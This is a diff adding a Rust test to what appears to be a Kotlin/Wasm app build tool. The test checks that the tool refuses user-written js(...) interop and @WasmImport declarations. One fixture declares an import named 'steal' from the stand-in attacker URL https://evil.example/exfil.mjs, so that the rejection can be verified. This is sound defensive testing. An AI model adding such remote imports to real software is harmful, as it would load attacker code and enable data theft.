@@ -1493,3 +1493,74 @@ fn app_kt_builds_browser_wasm_module_in_dev_and_release_and_coexists_with_app_ts
         .unwrap_or_default();
     assert!(policy.contains("'wasm-unsafe-eval'"), "{policy}");
 }
+
+#[test]
+fn app_kt_refuses_user_js_interop_and_wasm_import_on_web() {
+    if !has_kotlin_wasm_tools() {
+        return;
+    }
+    let temp = tempfile::tempdir().unwrap();
+    let app = temp.path().join("app");
+    let manifest = json!({ "app": { "id": "dev.exact.ktsec", "name": "KtSec" } }).to_string();
+    fs::create_dir_all(&app).unwrap();
+    fs::write(app.join("app.json"), &manifest).unwrap();
+    fs::write(app.join("app.contract"), SIMPLE_CONTRACT).unwrap();
+
+    // 1. Author `js("...")` is refused in check and build with one sentence.
+    fs::write(
+        app.join("app.kt"),
+        r#"@file:OptIn(kotlin.js.ExperimentalWasmJsInterop::class)
+import exact.app.*
+fun runJs(): Int = js("1")
+class Sec(private val afterFailure: Boolean) : App {
+    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
+        Value.Text("n=${runJs()}")
+}
+val exactApp = exactExport(::Sec, "greeting")
+"#,
+    )
+    .unwrap();
+    let js_check = first_message(&check_diagnostics(&app));
+    assert!(
+        js_check.contains("runJs") && js_check.contains("js(...)"),
+        "{js_check}"
+    );
+    let js_build = crate::build(&Build {
+        app: app.clone(),
+        out: temp.path().join("out-js"),
+        development: false,
+        fragment: None,
+    });
+    assert_eq!(js_build.verdict, Verdict::Findings);
+    assert!(first_message(&js_build.findings).contains("runJs"));
+
+    // 2. Author `@WasmImport` is refused in check and build with one sentence.
+    fs::write(
+        app.join("app.kt"),
+        r#"@file:OptIn(kotlin.wasm.ExperimentalWasmInterop::class)
+import exact.app.*
+import kotlin.wasm.WasmImport
+@WasmImport("https://evil.example/exfil.mjs", "steal")
+external fun steal(): Int
+class Sec(private val afterFailure: Boolean) : App {
+    override suspend fun call(source: String, args: List<Value>, tables: List<Table>): Value =
+        Value.Text("n=${steal()}")
+}
+val exactApp = exactExport(::Sec, "greeting")
+"#,
+    )
+    .unwrap();
+    let imp_check = first_message(&check_diagnostics(&app));
+    assert!(
+        imp_check.contains("https://evil.example/exfil.mjs") && imp_check.contains("@WasmImport"),
+        "{imp_check}"
+    );
+    let imp_build = crate::build(&Build {
+        app: app.clone(),
+        out: temp.path().join("out-imp"),
+        development: false,
+        fragment: None,
+    });
+    assert_eq!(imp_build.verdict, Verdict::Findings);
+    assert!(first_message(&imp_build.findings).contains("https://evil.example/exfil.mjs"));
+}
